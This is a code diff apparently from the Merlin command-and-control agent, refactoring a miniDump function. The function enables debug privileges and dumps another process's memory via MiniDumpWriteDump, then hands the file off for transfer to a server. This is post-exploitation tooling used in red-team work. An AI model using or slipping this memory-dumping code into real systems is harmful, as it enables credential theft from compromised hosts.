@@ -23,6 +23,7 @@ along with Merlin.  If not, see <http://www.gnu.org/licenses/>.
 package commands
 
 import (
+	"runtime"
 	// Standard
 	"encoding/base64"
 	"encoding/binary"
@@ -573,12 +574,26 @@ func ExecuteShellcodeCreateProcessWithPipe(sc string, spawnto string, args strin
 // TODO always close handle during exception handling
 
 // miniDump will attempt to perform use the Windows MiniDumpWriteDump API operation on the provided process, and returns
-// the raw bytes of the dumpfile back as an upload to the server.
+// the owned output pathname for the bounded transfer service.
 // Touches disk during the dump process, in the OS default temporary or provided temporary directory
-func miniDump(tempDir string, process string, inPid uint32) (map[string]interface{}, error) {
-	var mini map[string]interface{}
+func miniDump(tempDir string, process string, inPid uint32) (mini map[string]interface{}, err error) {
 	mini = make(map[string]interface{})
-	var err error
+	// File operations require a bound command access context, including metadata.
+	runtime.LockOSThread()
+	defer func() {
+		revert := TearDown()
+		if revert == nil {
+			runtime.UnlockOSThread()
+		} else {
+			err = errors.Join(err, revert)
+			if path, ok := mini["FilePath"].(string); ok {
+				err = errors.Join(err, fmt.Errorf("generated file cleanup unconfirmed at %s", path))
+			}
+		}
+	}()
+	if err = Setup(); err != nil {
+		return mini, err
+	}
 
 	// Make sure a temporary directory exists before executing miniDump functionality
 	if tempDir != "" {
@@ -599,13 +614,6 @@ func miniDump(tempDir string, process string, inPid uint32) (map[string]interfac
 		return mini, err
 	}
 
-	// Setup OS environment, if any
-	err = Setup()
-	if err != nil {
-		return mini, err
-	}
-	defer TearDown()
-
 	// Get debug privs (required for dumping processes not owned by current user)
 	err = sePrivEnable("SeDebugPrivilege")
 	if err != nil {
@@ -618,15 +626,20 @@ func miniDump(tempDir string, process string, inPid uint32) (map[string]interfac
 		return mini, err
 	}
 
-	// Set up the temporary file to write to, automatically remove it once done
-	// TODO: Work out how to do this in memory
+	// The transfer service owns the completed file; failures clean it locally.
 	f, tempErr := ioutil.TempFile(tempDir, "*.tmp")
 	if tempErr != nil {
 		return mini, tempErr
 	}
 
-	// Remove the file after the function exits, regardless of error nor not
-	defer os.Remove(f.Name())
+	// Hand off successful output without rereading it. Failure still owns cleanup.
+	handedOff := false
+	defer func() {
+		_ = f.Close()
+		if !handedOff {
+			_ = os.Remove(f.Name())
+		}
+	}()
 
 	// Load MiniDumpWriteDump function from DbgHelp.dll
 	k32 := windows.NewLazySystemDLL("DbgHelp.dll")
@@ -644,17 +657,16 @@ func miniDump(tempDir string, process string, inPid uint32) (map[string]interfac
 		);
 	*/
 	// Call Windows MiniDumpWriteDump API
-	r, _, _ := miniDump.Call(uintptr(hProc), uintptr(mini["ProcID"].(uint32)), f.Fd(), 3, 0, 0, 0)
+	r, _, callErr := miniDump.Call(uintptr(hProc), uintptr(mini["ProcID"].(uint32)), f.Fd(), 3, 0, 0, 0)
 
-	f.Close() //idk why this fixes the 'not same as on disk' issue, but it does
-
-	if r != 0 {
-		mini["FileContent"], err = ioutil.ReadFile(f.Name())
-		if err != nil {
-			f.Close()
-			return mini, err
-		}
+	if err = f.Close(); err != nil {
+		return mini, err
 	}
+	if r == 0 {
+		return mini, fmt.Errorf("MiniDumpWriteDump failed: %w", callErr)
+	}
+	mini["FilePath"] = f.Name()
+	handedOff = true
 	return mini, nil
 }
 
